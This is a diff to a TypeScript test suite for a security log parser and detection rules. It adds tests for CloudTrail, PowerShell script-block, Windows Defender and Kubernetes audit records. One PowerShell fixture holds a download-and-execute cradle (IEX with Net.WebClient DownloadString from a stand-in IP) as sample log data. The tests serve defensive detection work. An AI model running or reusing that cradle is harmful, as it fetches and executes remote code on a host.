@@ -4648,7 +4648,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 312;    // may only grow
+  const FIXED_FLOOR = 318;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -8699,6 +8699,111 @@ const covered = new Set<string>();
     `3db: …and which rule decided (got ${bar?.message})`);
   ok(!/ {2,}/.test(String(bar?.message)),
     `3db: an absent service leaves no gap in the text (got ${JSON.stringify(bar?.message)})`);
+}
+
+// ── 3dc. Text a parser damaged, rather than merely left thin ────────────────
+//
+// Found by sweeping every realistic record for a message that is visibly
+// broken — starting mid-token, ending mid-word, carrying a leftover empty
+// assignment, or a gap where a field went missing.
+{
+  // CloudTrail's `eventSource` — the AWS service that emitted the call —
+  // reached `source` and `application` but never the message, and rules match
+  // on the message. It is how organizations.amazonaws.com (org-level tampering)
+  // is told from iam.amazonaws.com. "AWS Organizations SCP Removed" requires
+  // `LeaveOrganization … organizations.amazonaws` and fired ZERO times.
+  const scp: any = parseLogLine(JSON.stringify({
+    eventVersion: "1.09",
+    userIdentity: { type: "IAMUser", arn: "arn:aws:iam::482915031744:user/jmalik",
+      accountId: "482915031744", userName: "jmalik" },
+    eventTime: "2026-08-08T14:22:31Z", eventSource: "organizations.amazonaws.com",
+    eventName: "LeaveOrganization", awsRegion: "us-east-1",
+    sourceIPAddress: "198.51.100.24", eventType: "AwsApiCall",
+    recipientAccountId: "482915031744" }));
+  ok(/organizations\.amazonaws\.com/.test(String(scp?.message)),
+    `3dc: CloudTrail names the service that emitted the call (got ${scp?.message})`);
+  // The separator was unconditional, so a non-error event left a trailing space
+  // or a gap — the visible hole where the FAILED clause would have gone.
+  ok(!/ {2,}/.test(String(scp?.message)) && !/\s$/.test(String(scp?.message)),
+    `3dc: no gap or trailing space where FAILED would be (got ${JSON.stringify(scp?.message)})`);
+
+  // PowerShell 4104. Three defects in one template.
+  const ps: any = parseLogLine(JSON.stringify({
+    EventTime: "2026-08-09 14:22:31", Hostname: "FIN-WS-2214",
+    Channel: "Microsoft-Windows-PowerShell/Operational", EventID: 4104,
+    Severity: "WARNING",
+    ScriptBlockText: "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/stage2.ps1')",
+    ScriptBlockId: "9f3c1b2d", Path: "", UserID: "CORP\\amcguire" }));
+  // `path ?? "script block"` — the channel sends `"Path": ""` for an interactive
+  // block, and `??` falls back only on null/undefined, so the fallback was
+  // unreachable on the shape that needs it and every 4104 rendered a gap.
+  ok(/script block/.test(String(ps?.message)) && !/ {2,}/.test(String(ps?.message)),
+    `3dc: an empty Path reaches the fallback, not a gap (got ${JSON.stringify(ps?.message)})`);
+  // `+ "..."` was appended whether or not anything was cut, so a 78-character
+  // script block claimed there was more to find, and handed a responder a
+  // command string that is not what ran.
+  ok(!/\.\.\.$/.test(String(ps?.message)) && !/…$/.test(String(ps?.message)),
+    `3dc: nothing was cut, so nothing claims it was (got ${String(ps?.message).slice(-40)})`);
+  ok(/stage2\.ps1'\)$/.test(String(ps?.message)),
+    `3dc: …and the script block ends where it really ends (got ${String(ps?.message).slice(-40)})`);
+  // A script block that IS longer than the cap must still be marked as cut —
+  // 100 characters was well inside a real loader one-liner, so every token past
+  // it was unsearchable.
+  const long = "Invoke-Expression ('" + "A".repeat(700) + "')";
+  const psLong: any = parseLogLine(JSON.stringify({
+    EventTime: "2026-08-09 14:22:31", Hostname: "FIN-WS-2214", EventID: 4104,
+    ScriptBlockText: long, Path: "", UserID: "CORP\\amcguire" }));
+  ok(/…$/.test(String(psLong?.message)),
+    `3dc: a genuinely cut script block says so (got ${String(psLong?.message).slice(-30)})`);
+  ok(String(psLong?.message).length > 400,
+    `3dc: …and the cap is a command line's, not 100 chars (got ${String(psLong?.message).length})`);
+
+  // Windows Defender ships the same event as JSON and as text. The JSON shape of
+  // EventID 1116 gets threatName / vendorSeverity / processName columns; the
+  // syslog shape got provider and channel and nothing else. The family name is
+  // in the message text either way, so no rule was dark — what breaks is a
+  // filter on threatName, which returns the JSON-shipped hosts and silently
+  // omits the syslog-shipped ones. A partial answer that looks complete.
+  const defSyslog: any = parseLogLine(
+    "2026-06-27T14:22:31.4560000Z Microsoft-Windows-Windows Defender/Operational "
+    + "EventID=1116 Category=Threat Detected: The antimalware platform detected malware "
+    + "or other potentially unwanted software. Threat Name: Trojan:Win32/Wacatac.B!ml "
+    + "Severity: Severe Category: Trojan Path: file:_C:\\Users\\Public\\update.exe "
+    + "Detection User: CONTOSO\\jdoe Action: Quarantine");
+  ok(defSyslog?.fields?.threatName === "Trojan:Win32/Wacatac.B!ml",
+    `3dc: the syslog shape names the malware family too (got ${JSON.stringify(defSyslog?.fields)})`);
+  ok(defSyslog?.fields?.vendorSeverity === "Severe" && defSyslog?.fields?.outcome === "Quarantine"
+     && /update\.exe/.test(String(defSyslog?.fields?.filePath)),
+    `3dc: …with the severity, the action taken and the file (got ${JSON.stringify(defSyslog?.fields)})`);
+  // `Action:`, `Path:` and `Severity:` are far too generic to read off an
+  // arbitrary Windows event, so the extraction is scoped to Defender's channel.
+  const winOther: any = parseLogLine(
+    "2026-06-27T14:22:31.4560000Z Microsoft-Windows-Security-Auditing/Operational "
+    + "EventID=4688 A new process has been created. Path: C:\\Windows\\System32\\cmd.exe "
+    + "Severity: Information Action: None");
+  ok(winOther?.fields?.threatName === undefined && winOther?.fields?.filePath === undefined,
+    `3dc: a non-Defender Windows event reads none of it (got ${JSON.stringify(winOther?.fields)})`);
+
+  // …and the rule this surfaced. "Kubernetes Secret Enumeration" matched
+  // `secrets` unanchored, which also matches `secretsmanager`, so it was
+  // counting AWS Secrets Manager GetSecretValue calls into its per-user
+  // threshold: five from one IAM principal would raise a Kubernetes alert on an
+  // estate with no Kubernetes at all. It was already doing this before the
+  // CloudTrail fix above; the fix would have added a second such record.
+  {
+    const k8sRule = (OUT_OF_BOX_RULES as any[]).find((r) => r?.name === "Kubernetes Secret Enumeration");
+    ok(!!k8sRule, "3dc: the Kubernetes secret rule is still shipped");
+    const cond = (k8sRule?.conditions ?? []).find((c: any) => c?.field === "message" && c?.operator === "regex");
+    const re = new RegExp(String(cond?.value ?? "").replace(/^\(\?i\)/, ""), "i");
+    for (const real of ["list secrets/ ns=kube-system by dev-user code=403",
+                        "get secrets/admin-token ns=kube-system by system:serviceaccount:default:app-sa",
+                        "AKS Audit: list secrets/? ns=prod user=system:serviceaccount:prod:deployer",
+                        'Failed to watch *v1.Secret: secrets is forbidden: User "sa" cannot watch resource']) {
+      ok(re.test(real), `3dc: a real Kubernetes secret read still matches (${real.slice(0, 50)})`);
+    }
+    ok(!re.test("GetSecretValue by arn:aws:iam::111:user/mallory service=secretsmanager.amazonaws.com resource=prod/db"),
+      "3dc: AWS Secrets Manager is not Kubernetes");
+  }
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
